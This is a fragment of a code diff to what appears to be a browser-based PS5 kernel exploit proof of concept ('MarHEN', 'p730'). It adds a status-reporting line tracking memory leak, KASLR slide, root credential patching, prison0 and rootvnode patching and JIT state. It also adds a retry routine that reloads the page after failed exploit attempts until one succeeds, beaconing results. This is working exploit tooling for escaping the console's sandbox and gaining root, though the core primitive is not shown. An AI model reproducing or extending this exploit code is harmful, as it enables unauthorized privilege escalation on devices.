+        p730Sync('P730$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|gpuDirect=${q.gpuDirectOk ? 1 : 0}|liveCred=0x${q.liveCred.toString(16)}|jitBits=${q.jitBitsOk ? 1 : 0}|jxOk=${q.jxOk ? 1 : 0}|elfOk=${q.elfOk ? 1 : 0}|jxRet=0x${q.jxRet.toString(16)}|jxRetOk=${q.jxRetOk ? 1 : 0}|jxPidOk=${q.jxPidOk ? 1 : 0}|jxNotifyOk=${q.jxNotifyOk ? 1 : 0}|jxSumOk=${q.jxSumOk ? 1 : 0}|jxMem=0x${q.jxMem.toString(16)}|fpOk=${q.fpPatchOk ? 1 : 0}|prison0=0x${q.fpPrison0.toString(16)}|rootvnode=0x${q.fpRootvnode.toString(16)}|phase=${q.phase}|err=${err}`);
         return true;
       }
       return false;
@@ -1841,4 +2019,39 @@ function poc_done() {
     return false;
   }
   return false;
+}
+
+// MarHEN auto-retry: reload on failure for consistent hits on fat PS5
+var P730_MAX_RETRIES = 3; // WebView leaks memory per fire, OOM after ~4
+var P730_RETRY_DELAY_MS = 2000;
+
+function poc_finish() {
+  var q = globalThis._p730q;
+  if (!q) return;
+
+  var retryKey = 'p730_retry';
+  var retryCount = 0;
+  try { retryCount = parseInt(sessionStorage.getItem(retryKey) || '0', 10); } catch (e) {}
+
+  var success = q.fpPatchOk || q.dbgRootFinal || q.rootOk;
+
+  if (success) {
+    try { sessionStorage.removeItem(retryKey); } catch (e) {}
+    beacon('P730RETRY', 'hit=1|attempts=' + (retryCount + 1));
+    flush_beacons();
+    return;
+  }
+
+  if (retryCount >= P730_MAX_RETRIES) {
+    beacon('P730RETRY', 'exhausted=1|attempts=' + (retryCount + 1) + '|ready=' + (q.exploitReady ? 1 : 0) + '|hit=' + q.hitFd);
+    flush_beacons();
+    try { sessionStorage.removeItem(retryKey); } catch (e) {}
+    return;
+  }
+
+  try { sessionStorage.setItem(retryKey, String(retryCount + 1)); } catch (e) {}
+  beacon('P730RETRY', 'retry=' + (retryCount + 1) + '/' + P730_MAX_RETRIES + '|ready=' + (q.exploitReady ? 1 : 0) + '|hit=' + q.hitFd + '|delay=' + P730_RETRY_DELAY_MS);
+  flush_beacons();
+
+  setTimeout(function() { window.location.reload(); }, P730_RETRY_DELAY_MS);
 }
